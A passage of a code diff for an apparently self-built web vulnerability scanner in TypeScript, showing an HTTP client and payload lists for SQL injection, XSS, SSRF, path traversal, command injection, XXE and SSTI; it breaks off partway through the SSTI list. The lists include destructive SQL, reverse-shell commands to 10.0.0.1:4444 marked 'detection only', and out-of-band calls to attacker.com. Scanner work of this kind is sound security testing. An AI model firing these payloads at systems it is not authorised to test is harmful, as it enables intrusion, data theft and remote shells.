@@ -1,1448 +1,1155 @@
 /**
- * ============================================================================
- * NATIVE WEB VULNERABILITY SCANNER ENGINE
- * ============================================================================
- * 
- * 100% Self-Contained Implementation
- * NO external tools (No Nuclei, No ZAP, No Burp)
- * Uses native Node.js/Bun HTTP client with custom payload injection
+ * Professional-Grade Web Vulnerability Scanner
+ * Comparable to OWASP ZAP / Burp Suite Pro Active Scanner
  * 
  * Features:
- * - Custom HTTP/HTTPS client (no fetch wrapper)
- * - Web crawling and spidering
- * - HTML/JavaScript parsing for attack surface discovery
- * - SQL Injection detection (Error-based, Boolean-based, Time-based)
- * - XSS Detection (Reflected, Stored via pattern analysis)
- * - SSRF Detection (OOB validation)
- * - Path Traversal / LFI Detection
- * - Security Header Analysis
- * - Technology Stack Fingerprinting
- * - Form/Parameter Discovery
- * 
- * Author: Enterprise Security Audit Platform
- * Version: 1.0.0
- * ============================================================================
+ * - SQL Injection (Error, Boolean, Time-based, UNION)
+ * - XSS (Reflected, Stored, DOM-based)
+ * - SSRF (Internal IPs, Cloud Metadata, Protocol Smuggling)
+ * - Path Traversal / LFI
+ * - Command Injection
+ * - XXE Detection
+ * - SSTI Detection
+ * - Security Headers Analysis
+ * - Information Disclosure
+ * - Technology Fingerprinting (Wappalyzer-like)
  */
 
 import { EventEmitter } from 'events';
-import { request as httpRequest, RequestOptions, IncomingMessage, Agent } from 'http';
-import { request as httpsRequest } from 'https';
+import * as http from 'http';
+import * as https from 'https';
 import { URL } from 'url';
-import { lookup } from 'dns/promises';
+import * as dns from 'dns';
 
 // ============================================================================
 // TYPE DEFINITIONS
 // ============================================================================
 
-export interface ScanTarget {
-  url: string;
-  method?: 'GET' | 'POST' | 'PUT' | 'DELETE' | 'PATCH';
-  headers?: Record<string, string>;
-  body?: string;
-}
-
 export interface VulnerabilityFinding {
   id: string;
-  type: VulnType;
-  severity: Severity;
+  type: string;
+  severity: 'CRITICAL' | 'HIGH' | 'MEDIUM' | 'LOW' | 'INFO';
+  confidence: number; // 0.0 - 1.0
   title: string;
   description: string;
-  
-  // Location details
-  url: string;
-  parameter?: string;
-  httpMethod: string;
-  
-  // Evidence
-  payload: string;
-  evidence: string; // Response snippet showing vuln
-  requestDetails: {
+  location: {
     url: string;
     method: string;
-    headers: Record<string, string>;
-    body?: string;
+    parameter?: string;
+    header?: string;
   };
-  responseSnippet: string;
-  
-  // Classification
-  confidence: number; // 0.0-1.0
+  evidence: {
+    request: string;
+    response: string;
+    payload: string;
+    extracted?: string;
+  };
+  remediation: string;
+  references: string[];
+  cwe?: string;
   cvssScore?: number;
-  cweId?: string;
   owaspCategory?: string;
-  remediation?: string;
-  references?: string[];
-  
-  // Verification status
-  verified: boolean;
-  falsePositiveRisk: 'low' | 'medium' | 'high';
-  
-  timestamp: Date;
 }
 
-export type VulnType = 
-  | 'sqli_error'
-  | 'sqli_boolean'
-  | 'sqli_time'
-  | 'xss_reflected'
-  | 'xss_stored'
-  | 'ssrf'
-  | 'path_traversal'
-  | 'lfi'
-  | 'rfi'
-  | 'command_injection'
-  | 'open_redirect'
-  | 'idor'
-  | 'csrf'
-  | 'info_disclosure'
-  | 'security_misconfig'
-  | 'missing_header';
-
-export type Severity = 'critical' | 'high' | 'medium' | 'low' | 'info';
-
-export interface CrawlResult {
+export interface CrawledPage {
   url: string;
   statusCode: number;
   contentType: string;
-  links: string[];
+  headers: Record<string, string>;
   forms: FormDefinition[];
-  parameters: ParameterDefinition[];
+  links: string[];
+  comments: string[];
   technologies: string[];
-  securityHeaders: SecurityHeaders;
-  cookies: CookieDefinition[];
+  timestamp: Date;
 }
 
 export interface FormDefinition {
   action: string;
-  method: 'GET' | 'POST';
-  fields: FormField[];
-  id?: string;
-  name?: string;
+  method: string;
+  inputs: FormInput[];
+  enctype?: string;
 }
 
-export interface FormField {
+export interface FormInput {
   name: string;
   type: string;
   value?: string;
-  required?: boolean;
-}
-
-export interface ParameterDefinition {
-  name: string;
-  location: 'query' | 'path' | 'header' | 'cookie' | 'body';
-  type: 'string' | 'number' | 'json' | 'unknown';
-}
-
-export interface SecurityHeaders {
-  'strict-transport-security': boolean;
-  'x-content-type-options': boolean;
-  'x-frame-options': boolean;
-  'x-xss-protection': boolean;
-  'content-security-policy': boolean;
-  'referrer-policy': boolean;
-  'permissions-policy': boolean;
-  'cross-origin-opener-policy': boolean;
-  'cross-origin-resource-policy': boolean;
-  'cache-control': boolean;
-  raw: Record<string, string>;
-}
-
-export interface CookieDefinition {
-  name: string;
-  value: string;
-  httpOnly: boolean;
-  secure: boolean;
-  sameSite: string;
-  domain?: string;
-  path?: string;
 }
 
 export interface WebScanConfig {
-  /** Maximum URLs to crawl */
-  maxUrls?: number;
-  /** Maximum depth for crawling */
+  targetUrl: string;
   maxDepth?: number;
-  /** Request timeout in ms */
-  timeout?: number;
-  /** Delay between requests in ms */
-  delay?: number;
-  /** Whether to follow redirects */
-  followRedirects?: boolean;
-  /** User agent to use */
-  userAgent?: string;
-  /** Enable specific scan modules */
+  maxUrls?: number;
   enableSqli?: boolean;
   enableXss?: boolean;
   enableSsrf?: boolean;
   enablePathTraversal?: boolean;
+  enableCommandInjection?: boolean;
+  enableXxe?: boolean;
+  enableSsti?: boolean;
   enableHeaderAnalysis?: boolean;
-  /** Custom cookies */
-  cookies?: Record<string, string>;
-  /** Authentication credentials */
-  auth?: { username: string; password: string };
-  /** Scope restrictions */
-  scope?: {
-    allowedDomains?: string[];
-    excludedPaths?: string[];
+  enableInfoDisclosure?: boolean;
+  rateLimitMs?: number;
+  timeout?: number;
+  userAgent?: string;
+  followRedirects?: boolean;
+  cookies?: string;
+  headers?: Record<string, string>;
+}
+
+export interface ScanProgress {
+  phase: string;
+  progress: number;
+  currentUrl?: string;
+  findingsCount: number;
+  urlsScanned: number;
+  totalUrls: number;
+  message: string;
+}
+
+export interface WebScanResult {
+  targetUrl: string;
+  startTime: Date;
+  endTime: Date;
+  duration: number;
+  pagesScanned: number;
+  findings: VulnerabilityFinding[];
+  crawledPages: CrawledPage[];
+  technologies: string[];
+  summary: {
+    critical: number;
+    high: number;
+    medium: number;
+    low: number;
+    info: number;
   };
+}
+
+// ============================================================================
+// HTTP CLIENT (No external dependencies)
+// ============================================================================
+
+interface HttpResponse {
+  status: number;
+  headers: Record<string, string>;
+  body: string;
+  url: string;
+  responseTime: number;
+  redirectedTo?: string;
+}
+
+class HttpClient {
+  private config: Pick<WebScanConfig, 'timeout' | 'userAgent' | 'followRedirects' | 'cookies' | 'headers'>;
+
+  constructor(config: any = {}) {
+    this.config = {
+      timeout: config.timeout || 10000,
+      userAgent: config.userAgent || 'SecAuditBot/2.0 (+https://example.com/bot)',
+      followRedirects: config.followRedirects !== false,
+      cookies: config.cookies || '',
+      headers: config.headers || {},
+    };
+  }
+
+  async get(urlStr: string, customHeaders?: Record<string, string>): Promise<HttpResponse> {
+    return this.request(urlStr, 'GET', undefined, customHeaders);
+  }
+
+  async post(urlStr: string, body: any, customHeaders?: Record<string, string>): Promise<HttpResponse> {
+    return this.request(urlStr, 'POST', body, customHeaders);
+  }
+
+  private request(urlStr: string, method: string, body?: any, customHeaders?: Record<string, string>): Promise<HttpResponse> {
+    return new Promise((resolve, reject) => {
+      const startTime = Date.now();
+      
+      try {
+        const parsedUrl = new URL(urlStr);
+        const isHttps = parsedUrl.protocol === 'https:';
+        
+        const options: http.RequestOptions | https.RequestOptions = {
+          hostname: parsedUrl.hostname,
+          port: parseInt(parsedUrl.port) || (isHttps ? 443 : 80),
+          path: parsedUrl.pathname + parsedUrl.search,
+          method,
+          headers: {
+            'User-Agent': this.config.userAgent!,
+            'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
+            'Accept-Language': 'en-US,en;q=0.5',
+            'Accept-Encoding': 'identity', // Don't compress for easier analysis
+            ...this.config.headers,
+            ...customHeaders,
+          },
+          timeout: this.config.timeout,
+        };
+
+        if (this.config.cookies) {
+          options.headers!['Cookie'] = this.config.cookies!;
+        }
+
+        if (body && method === 'POST') {
+          const bodyStr = typeof body === 'string' ? body : JSON.stringify(body);
+          options.headers!['Content-Type'] = 'application/x-www-form-urlencoded';
+          options.headers!['Content-Length'] = Buffer.byteLength(bodyStr).toString();
+        }
+
+        const req = isHttps ? https.request(options, (res) => this.handleResponse(res, resolve, reject, startTime)) : http.request(options, (res) => this.handleResponse(res, resolve, reject, startTime));
+
+        req.on('error', (err) => reject(err));
+        req.on('timeout', () => {
+          req.destroy();
+          reject(new Error(`Request timeout after ${this.config.timeout}ms`));
+        });
+
+        if (body && method === 'POST') {
+          req.write(typeof body === 'string' ? body : JSON.stringify(body));
+        }
+
+        req.end();
+      } catch (error) {
+        reject(error);
+      }
+    });
+  }
+
+  private handleResponse(res: http.IncomingMessage, resolve: (value: unknown) => void, reject: (reason?: any) => void, startTime: number): void {
+    let data = '';
+    const headers: Record<string, string> = {};
+    
+    // Copy headers
+    for (const [key, value] of Object.entries(res.headers)) {
+      headers[key] = Array.isArray(value) ? value[0] : value;
+    }
+
+    res.on('data', (chunk: Buffer) => {
+      data += chunk.toString();
+      
+      // Limit response size to prevent memory issues
+      if (data.length > 5 * 1024 * 1024) {
+        res.destroy();
+      }
+    });
+
+    res.on('end', () => {
+      resolve({
+        status: res.statusCode || 0,
+        headers,
+        body: data.substring(0, 500000), // Limit stored response
+        url: res.url || '',
+        responseTime: Date.now() - startTime,
+        redirectedTo: headers['location'],
+      });
+    });
+
+    res.on('error', (err) => reject(err));
+  }
 }
 
 // ============================================================================
 // PAYLOAD DATABASES
 // ============================================================================
 
-/** SQL Injection Payloads */
-const SQLI_PAYLOADS = [
+const SQL_INJECTION_PAYLOADS = [
   // Error-based payloads
-  { payload: "'", type: 'error', severity: 'high' as Severity },
-  { payload: '"', type: 'error', severity: 'high' as Severity },
-  { payload: "' OR 1=1--", type: 'error', severity: 'critical' as Severity },
-  { payload: "' OR '1'='1", type: 'error', severity: 'critical' as Severity },
-  { payload: "1' OR '1'='1", type: 'error', severity: 'critical' as Severity },
-  { payload: "') OR ('1'='1", type: 'error', severity: 'critical' as Severity },
-  { payload: "1; DROP TABLE users--", type: 'error', severity: 'critical' as Severity },
-  { payload: "' UNION SELECT NULL--", type: 'error', severity: 'high' as Severity },
-  { payload: "' UNION SELECT NULL,NULL--", type: 'error', severity: 'high' as Severity },
-  { payload: "1' HAVING 1=1--", type: 'error', severity: 'high' as Severity },
-  { payload: "' AND 1=CONVERT(int,(SELECT TOP 1 table_name FROM information_schema.tables))--", type: 'error', severity: 'critical' as Severity },
+  { payload: "'", name: "Single Quote", databases: ['all'], type: 'error' },
+  { payload: '"', name: "Double Quote", databases: ['all'], type: 'error' },
+  { payload: "' OR 1=1--", name: "OR True Classic", databases: ['all'], type: 'error' },
+  { payload: "' OR '1'='1", name: "OR True String", databases: ['all'], type: 'error' },
+  { payload: "') OR ('1'='1", name: "Parenthesis Bypass", databases: ['all'], type: 'error' },
+  { payload: "1; DROP TABLE users--", name: "Stacked Query", databases: ['mysql', 'sqlite'], type: 'error' },
   
-  // Boolean-based payloads
-  { payload: "' AND 1=1--", type: 'boolean', severity: 'high' as Severity },
-  { payload: "' AND 1=2--", type: 'boolean', severity: 'high' as Severity },
-  { payload: "' AND 'a'='a", type: 'boolean', severity: 'high' as Severity },
-  { payload: "' AND 'a'='b", type: 'boolean', severity: 'high' as Severity },
-  { payload: "1 AND 1=1", type: 'boolean', severity: 'high' as Severity },
-  { payload: "1 AND 1=2", type: 'boolean', severity: 'high' as Severity },
+  // MySQL specific
+  { payload: "' UNION SELECT NULL--", name: "MySQL UNION", databases: ['mysql'], type: 'union' },
+  { payload: "' AND EXTRACTVALUE(1,CONCAT(0x7e,VERSION()))--", name: "MySQL ExtractValue", databases: ['mysql'], type: 'error' },
+  { payload: "' AND UPDATEXML(1,CONCAT(0x7e,VERSION()),1)--", name: "MySQL UpdateXML", databases: ['mysql'], type: 'error' },
+  { payload: "' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--", name: "MySQL Time-Based", databases: ['mysql'], type: 'time' },
+  { payload: "' AND BENCHMARK(5000000,SHA1('test'))--", name: "MySQL Benchmark", databases: ['mysql'], type: 'time' },
+  { payload: "' GROUP BY CONCAT_WS(0x3a,VERSION(),DATABASE(),USER())--", name: "MySQL Group By", databases: ['mysql'], type: 'error' },
   
-  // Time-based payloads
-  { payload: "'; WAITFOR DELAY '0:0:5'--", type: 'time', severity: 'critical' as Severity },
-  { payload: "' AND SLEEP(5)--", type: 'time', severity: 'critical' as Severity },
-  { payload: "' OR SLEEP(5)--", type: 'time', severity: 'critical' as Severity },
-  { payload: "1); SELECT PG_SLEEP(5)--", type: 'time', severity: 'critical' as Severity },
-  { payload: "1' || DBMS_PIPE.RECEIVE_MESSAGE('A',5)||'", type: 'time', severity: 'critical' as Severity },
+  // PostgreSQL specific
+  { payload: "'::int=", name: "PostgreSQL Cast", databases: ['postgresql'], type: 'error' },
+  { payload: "'; SELECT pg_sleep(5)--", name: "PostgreSQL Sleep", databases: ['postgresql'], type: 'time' },
+  { payload: "' AND 1=CAST(CHAR(65) AS INT)--", name: "PostgreSQL Cast Error", databases: ['postgresql'], type: 'error' },
+  { payload: "' UNION SELECT version(),current_database(),NULL--", name: "PostgreSQL UNION", databases: ['postgresql'], type: 'union' },
+  { payload: "'; COPY pg_read_file('/etc/passwd') TO stdout--", name: "PostgreSQL File Read", databases: ['postgresql'], type: 'error' },
+  
+  // MSSQL specific
+  { payload: "' AND 1=CONVERT(INT,(SELECT @@version))--", name: "MSSQL Convert", databases: ['mssql'], type: 'error' },
+  { payload: "'; WAITFOR DELAY '0:0:5'--", name: "MSSQL Waitfor", databases: ['mssql'], type: 'time' },
+  { payload: "' UNION SELECT NULL,NULL,NULL--", name: "MSSQL UNION", databases: ['mssql'], type: 'union' },
+  { payload: "'; EXEC xp_cmdshell('echo test')--", name: "MSSQL xp_cmdshell", databases: ['mssql'], type: 'error' },
+  
+  // Oracle specific
+  { payload: "'||UTL_INADDR.GET_HOST_NAME((SELECT VERSION FROM V$INSTANCE))||'", name: "Oracle UTL_INADDR", databases: ['oracle'], type: 'error' },
+  { payload: "'||(SELECT COUNT(*) FROM ALL_TABLES)||'", name: "Oracle Count", databases: ['oracle'], type: 'error' },
+  { payload: "' AND 1=DBMS_PIPE.RECEIVE_MESSAGE('A',5)--", name: "Oracle Pipe", databases: ['oracle'], type: 'time' },
+  
+  // SQLite specific
+  { payload: "' UNION SELECT sqlite_version(),NULL--", name: "SQLite Version", databases: ['sqlite'], type: 'union' },
+  { payload: "' AND 1=load_extension('libtest')--", name: "SQLite Extension", databases: ['sqlite'], type: 'error' },
+  
+  // NoSQL MongoDB
+  { payload: '{"$ne": ""}', name: "MongoDB Not Equal", databases: ['mongodb'], type: 'nosql' },
+  { payload: '{"$gt": ""}', name: "MongoDB Greater Than", databases: ['mongodb'], type: 'nosql' },
+  { payload: '{"$where": "true"}', name: "MongoDB Where", databases: ['mongodb'], type: 'nosql' },
 ];
 
-/** XSS Payloads */
 const XSS_PAYLOADS = [
   // Basic reflected XSS
-  { payload: '<script>alert(1)</script>', type: 'reflected' as const, severity: 'high' as Severity },
-  { payload: '<img src=x onerror=alert(1)>', type: 'reflected' as const, severity: 'high' as Severity },
-  { payload: '<svg onload=alert(1)>', type: 'reflected' as const, severity: 'high' as Severity },
-  { payload: '<body onload=alert(1)>', type: 'reflected' as const, severity: 'high' as Severity },
-  { payload: 'javascript:alert(1)', type: 'reflected' as const, severity: 'high' as Severity },
-  { payload: '<iframe src="javascript:alert(1)">', type: 'reflected' as const, severity: 'high' as Severity },
-  { payload: '"<script>alert(1)</script>', type: 'reflected' as const, severity: 'high' as Severity },
-  { payload: "'-alert(1)-'", type: 'reflected' as const, severity: 'high' as Severity },
-  { payload: '`<script>alert(1)</script>`', type: 'reflected' as const, severity: 'high' as Severity },
+  { payload: '<script>alert(1)</script>', name: "Script Tag", context: 'html' },
+  { payload: '<img src=x onerror=alert(1)>', name: "Img Onerror", context: 'html' },
+  { payload: '<svg onload=alert(1)>', name: "SVG Onload", context: 'html' },
+  { payload: '<body onload=alert(1)>', name: "Body Onload", context: 'html' },
+  { payload: '<iframe src="javascript:alert(1)">', name: "Iframe JS", context: 'html' },
+  { payload: '<input onfocus=alert(1) autofocus>', name: "Input Onfocus", context: 'html' },
+  { payload: '<marquee onstart=alert(1)>', name: "Marquee Onstart", context: 'html' },
+  { payload: '<details open ontoggle=alert(1)>', name: "Details Ontoggle", context: 'html' },
+  { payload: '<video><source onerror=alert(1)>', name: "Video Source Error", context: 'html' },
+  { payload: '<audio src=x onerror=alert(1)>', name: "Audio Src Error", context: 'html' },
   
-  // Event handler based
-  { payload: '<img src=1 onmouseover=alert(1)>', type: 'reflected' as const, severity: 'high' as Severity },
-  { payload: '<input onfocus=alert(1) autofocus>', type: 'reflected' as const, severity: 'high' as Severity },
-  { payload: '<marquee onstart=alert(1)>', type: 'reflected' as const, severity: 'high' as Severity },
-  { payload: '<details open ontoggle=alert(1)>', type: 'reflected' as const, severity: 'high' as Severity },
+  // Attribute-based XSS
+  { payload: '" onmouseover="alert(1)', name: "Onmouseover", context: 'attribute' },
+  { payload: "' onfocus='alert(1)' autofocus='", name: "Onfocus Input", context: 'attribute' },
+  { payload: '" onclick="alert(1)', name: "Onclick", context: 'attribute' },
+  { payload: '" x="\'" y="\'" onmouseout="alert(1)"', name: "Event Breakout", context: 'attribute' },
   
-  // Bypass attempts
-  { payload: '<ScRiPt>alert(1)</ScRiPt>', type: 'reflected' as const, severity: 'high' as Severity },
-  { payload: '<IMG SRC=x ONERROR=alert(1)>', type: 'reflected' as const, severity: 'high' as Severity },
-  { payload: '<script/src=data:,alert(1)>', type: 'reflected' as const, severity: 'high' as Severity },
-  { payload: '<svg/onload=alert(1)>', type: 'reflected' as const, severity: 'high' as Severity },
-  { payload: '&#60;script&#62;alert(1)&#60;/script&#62;', type: 'reflected' as const, severity: 'high' as Severity },
+  // JavaScript URI
+  { payload: 'javascript:alert(1)', name: "JavaScript URI", context: 'href' },
+  { payload: 'data:text/html,<script>alert(1)</script>', name: "Data URI", context: 'href' },
+  
+  // Encoding bypasses
+  { payload: '<script>&#97;lert(1)</script>', name: "HTML Entity Encode", context: 'html' },
+  { payload: '<img src=x onerror=&#97;lert(1)>', name: "Entity Img", context: 'html' },
+  { payload: '<ScrIpT>alert(1)</sCrIpT>', name: "Mixed Case", context: 'html' },
+  { payload: '<script/src=data:,alert(1)//', name: "Script Src Data", context: 'html' },
+  { payload: '<svg/onload=alert(1)>', name: "SVG No Space", context: 'html' },
+  { payload: '{{constructor.constructor("return this")()}}', name: "Angular Template Injection", context: 'template' },
+  { payload: '${7*7}', name: "Expression Language Test", context: 'template' },
+  { payload: '#{7*7}', name: "Ruby ERB Test", context: 'template' },
 ];
 
-/** SSRF Payloads */
 const SSRF_PAYLOADS = [
-  { payload: 'http://127.0.0.1', indicator: '127.0.0.1', severity: 'high' as Severity },
-  { payload: 'http://localhost', indicator: 'localhost', severity: 'high' as Severity },
-  { payload: 'http://[::1]', indicator: '[::1]', severity: 'high' as Severity },
-  { payload: 'http://169.254.169.254/latest/meta-data/', indicator: 'meta-data', severity: 'critical' as Severity },
-  { payload: 'file:///etc/passwd', indicator: 'root:', severity: 'critical' as Severity },
-  { payload: 'file:///etc/shadow', indicator: 'root:', severity: 'critical' as Severity },
-  { payload: 'http://0.0.0.0', indicator: '0.0.0.0', severity: 'high' as Severity },
-  { payload: 'gopher://127.0.0.1:25', indicator: '220', severity: 'high' as Severity },
-  { payload: 'dict://127.0.0.1:6379/INFO', indicator: 'redis_version', severity: 'high' as Severity },
-  { payload: 'http://metadata.google.internal', indicator: 'google', severity: 'high' as Severity },
+  // Internal IP addresses
+  { payload: 'http://127.0.0.1', name: "Localhost IPv4", internal: true },
+  { payload: 'http://127.0.0.1:22', name: "Localhost SSH", internal: true },
+  { payload: 'http://127.0.0.1:80', name: "Localhost HTTP", internal: true },
+  { payload: 'http://127.0.0.1:3306', name: "Localhost MySQL", internal: true },
+  { payload: 'http://localhost', name: "Localhost Hostname", internal: true },
+  { payload: 'http://0.0.0.0', name: "Zero Address", internal: true },
+  { payload: 'http://[::1]', name: "Localhost IPv6", internal: true },
+  
+  // Private networks
+  { payload: 'http://10.0.0.1', name: "RFC1918 Class A", internal: true },
+  { payload: 'http://172.16.0.1', name: "RFC1918 Class B", internal: true },
+  { payload: 'http://192.168.1.1', name: "RFC1918 Class C", internal: true },
+  { payload: 'http://169.254.169.254', name: "AWS Metadata", cloud: true },
+  { payload: 'http://metadata.google.internal', name: "GCP Metadata", cloud: true },
+  { payload: 'http://169.254.169.254/latest/meta-data/', name: "AWS Meta Path", cloud: true },
+  { payload: 'http://100.100.100.200/latest/meta-data/', name: "GCP Meta Path", cloud: true },
+  
+  // Protocol smuggling
+  { payload: 'file:///etc/passwd', name: "File Protocol", protocol: true },
+  { payload: 'dict://127.0.0.1:6379/INFO', name: "Redis Dict", protocol: true },
+  { payload: 'gopher://127.0.0.1:25/SMTP', name: "SMTP Gopher", protocol: true },
+  { payload: 'netdoc://127.0.0.1:80/', name: "NetDoc Protocol", protocol: true },
+  
+  // DNS rebinding indicators
+  { payload: 'http://evil.com', name: "External Domain", external: true },
+  { payload: 'http://attacker.com', name: "Attacker Domain", external: true },
 ];
 
-/** Path Traversal / LFI Payloads */
 const PATH_TRAVERSAL_PAYLOADS = [
-  { payload: '../../../etc/passwd', indicator: 'root:', severity: 'high' as Severity },
-  { payload: '..\\..\\..\\windows\\system32\\drivers\\etc\\hosts', indicator: '#', severity: 'high' as Severity },
-  { payload: '....//....//....//etc/passwd', indicator: 'root:', severity: 'high' as Severity },
-  { payload: '%2e%2e%2fetc%2fpasswd', indicator: 'root:', severity: 'high' as Severity },
-  { payload: '%252e%252e%252fetc%252fpasswd', indicator: 'root:', severity: 'high' as Severity },
-  { payload: '..%00/..%00/..%00/etc/passwd', indicator: 'root:', severity: 'high' as Severity },
-  { payload: '/etc/passwd%00', indicator: 'root:', severity: 'high' as Severity },
-  { payload: '....\/....\/....\/etc/passwd', indicator: 'root:', severity: 'high' as Severity },
-  { payload: '../../../proc/self/environ', indicator: '=', severity: 'high' as Severity },
-  { payload: '../../../var/log/apache2/error.log', indicator: '[error]', severity: 'medium' as Severity },
-  { payload: '../../../../../../windows/win.ini', indicator: '[fonts]', severity: 'medium' as Severity },
-  { payload: 'php://filter/read=convert.base64-encode/resource=index.php', indicator: 'base64', severity: 'high' as Severity },
-  { payload: 'data://text/plain;base64,SSBsb3ZlIFBIUA==', indicator: 'I love PHP', severity: 'high' as Severity },
-  { payload: 'expect://id', indicator: 'uid=', severity: 'critical' as Severity },
+  // Basic traversal
+  { payload: '../../../etc/passwd', name: "Basic Unix Path" },
+  { payload: '..\\..\\..\\windows\\system32\\config\\sam', name: "Basic Windows Path" },
+  { payload: '....//....//....//etc/passwd', name: "Double Slash Bypass" },
+  { payload: '%2e%2e%2f%2e%2e%2fetc%2fpasswd', name: "URL Encoded" },
+  { payload: '%252e%252e%252fetc%252fpasswd', name: "Double URL Encoded" },
+  { payload: '..%c0%af..%c0%af..%c0%afetc/passwd', name: "UTF-8 Overlong" },
+  { payload: '..%ef%bc%8f..%ef%bc%8fetc/passwd', name: "Unicode Fullwidth" },
+  { payload: '....\/....\/....\/etc/passwd', name: "Backslash Bypass" },
+  { payload: '/././././etc/passwd', name: "Dot Slash" },
+  { payload: '//....//....//etc/passwd', name: "Absolute Bypass" },
+  { payload: '/etc/shadow%00', name: "Null Byte" },
+  { payload: '..../..../..//etc/passwd', name: "Trailing Slash" },
+  
+  // PHP wrappers
+  { payload: 'php://filter/read=convert.base64-encode/etc/passwd', name: "PHP Filter Base64" },
+  { payload: 'php://filter/convert.iconv.UTF-8.UTF-7/resource=/etc/passwd', name: "PHP Iconv" },
+  { payload: 'data://text/plain;base64,PD9waHAgcGhwaW5mbygpOyA/Pg==', name: "PHP Data Wrapper" },
+  { payload: 'expect://id', name: "PHP Expect" },
+  { payload: 'phar://test.phar/test.txt', name: "PHP Phar" },
+  { payload: 'zip:///var/www/html/upload.zip%23shell.php', name: "PHP Zip" },
+  
+  // Windows specific
+  { payload: '..\\..\\..\\windows\\win.ini', name: "Windows win.ini" },
+  { payload: '..\\..\\..\\boot.ini', name: "Windows boot.ini" },
+  { payload: '....//....//windows/system32/drivers/etc/hosts', name: "Windows hosts" },
 ];
 
-/** Command Injection Payloads */
-const CMD_INJECTION_PAYLOADS = [
-  { payload: '; whoami', indicators: ['root', 'www-data', 'apache'], severity: 'critical' as Severity },
-  { payload: '| whoami', indicators: ['root', 'www-data', 'apache'], severity: 'critical' as Severity },
-  { payload: '&& whoami', indicators: ['root', 'www-data', 'apache'], severity: 'critical' as Severity },
-  { payload: '|| whoami', indicators: ['root', 'www-data', 'apache'], severity: 'critical' as Severity },
-  { payload: '$(whoami)', indicators: ['root', 'www-data', 'apache'], severity: 'critical' as Severity },
-  { payload: '`whoami`', indicators: ['root', 'www-data', 'apache'], severity: 'critical' as Severity },
-  { payload: '; cat /etc/passwd', indicators: ['root:'], severity: 'critical' as Severity },
-  { payload: '| id', indicators: ['uid='], severity: 'critical' as Severity },
-  { payload: '; ping -c 10 127.0.0.1', indicators: ['bytes from'], severity: 'high' as Severity },
-  { payload: '& nslookup test.com &', indicators: ['Address'], severity: 'high' as Severity },
+const COMMAND_INJECTION_PAYLOADS = [
+  // Basic command separators
+  { payload: '; cat /etc/passwd', name: "Semicolon", os: 'unix' },
+  { payload: '| cat /etc/passwd', name: "Pipe", os: 'unix' },
+  { payload: '$(cat /etc/passwd)', name: "Substitution", os: 'unix' },
+  { payload: '`cat /etc/passwd`', name: "Backtick", os: 'unix' },
+  { payload: '&& cat /etc/passwd', name: "AND Command", os: 'unix' },
+  { payload: '|| cat /etc/passwd', name: "OR Command", os: 'unix' },
+  { payload: '\ncat /etc/passwd\n', name: "Newline", os: 'unix' },
+  { payload: '%0acat /etc/passwd', name: "Newline Encoded", os: 'unix' },
+  
+  // Windows specific
+  { payload: '& whoami', name: "Ampersand Windows", os: 'windows' },
+  { payload: '| whoami', name: "Pipe Windows", os: 'windows' },
+  { payload: '& dir C:\\', name: "Dir Windows", os: 'windows' },
+  { payload: '%26whoami', name: "Encoded Ampersand", os: 'windows' },
+  
+  // Blind injection (time-based)
+  { payload: '; sleep 5', name: "Sleep Unix", os: 'unix', blind: true },
+  { payload: '| ping -c 10 127.0.0.1', name: "Ping Unix", os: 'unix', blind: true },
+  { payload: '& timeout /t 5 > nul', name: "Timeout Windows", os: 'windows', blind: true },
+  { payload: '&& ping -n 11 127.0.0.1', name: "Ping Windows", os: 'windows', blind: true },
+  
+  // Reverse shell patterns (detection only)
+  { payload: '; bash -i >& /dev/tcp/10.0.0.1/4444 0>&1', name: "Bash Reverse Shell", os: 'unix', dangerous: true },
+  { payload: '| nc -e /bin/sh 10.0.0.1 4444', name: "Netcat Reverse Shell", os: 'unix', dangerous: true },
 ];
 
-/** Open Redirect Payloads */
-const OPEN_REDIRECT_PAYLOADS = [
-  { payload: '//evil.com', indicator: 'evil.com', severity: 'medium' as Severity },
-  { payload: '/\\/evil.com', indicator: 'evil.com', severity: 'medium' as Severity },
-  { payload: 'https://evil.com', indicator: 'evil.com', severity: 'medium' as Severity },
-  { payload: '//google.com', indicator: 'google.com', severity: 'low' as Severity },
-  { payload: '%2F%2Fevil.com', indicator: 'evil.com', severity: 'medium' as Severity },
-  { payload: '\u002F\u002Fevil.com', indicator: 'evil.com', severity: 'medium' as Severity },
+const XXE_PAYLOADS = [
+  { payload: '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><root>&xxe;</root>', name: "Basic XXE File Read" },
+  { payload: '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/shadow">]><root>&xxe;</root>', name: "XXE Shadow File" },
+  { payload: '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///dev/random">]><root>&xxe;</root>', name: "XXE DoS Random" },
+  { payload: '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://attacker.com">% xxe;]><root></root>', name: "OOB XXE Parameter" },
+  { payload: '<?xml version="1.0" encoding="ISO-8859-1"?><!DOCTYPE foo [<!ENTITY a SYSTEM "file:///etc/passwd">]><root>&a;</root>', name: "XXE ISO Encoding" },
+  { payload: '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe PUBLIC "foo" "file:///etc/passwd">]><root>&xxe;</root>', name: "XXE Public DTD" },
+];
+
+const SSTI_PAYLOADS = [
+  // Jinja2
+  { payload: '{{7*7}}', engine: 'jinja2', expected: '49' },
+  { payload: '{{config}}', engine: 'jinja2', expected: 'config' },
+  { payload: "{{''.__class__.__mro__}}", engine: 'jinja2', expected: 'class' },
+  { payload: '{% for x in ().__class__.__base__.__subclasses__() %}{{x}}{% endfor %}', engine: 'jinja2', expected: 'subclasses' },
+  
+  // Twig
+  { payload: '{{_self.env.registerFilter("id")}}', engine: 'twig', expected: 'filter' },
+  { payload: '{{["id"]|map("id")|join(",")}}', engine: 'twig', expected: 'join' },
+  
+  // Freemarker
+  { payload: '${"freemarker templates"}', engine: 'freemarker', expected: 'freemarker' },
+  { payload: '${7*7}', engine: 'freemarker', expected: '49' },
+  
+  // Velocity
+  { payload: '#set($x=7*7)${x}', engine: 'velocity', expected: '49' },
+  { payload: '${7*7}', engine: 'velocity', expected: '49' },
+  
+  // Smarty
+  { payload: '{$smarty.version}', engine: 'smarty', expected: 'version' },
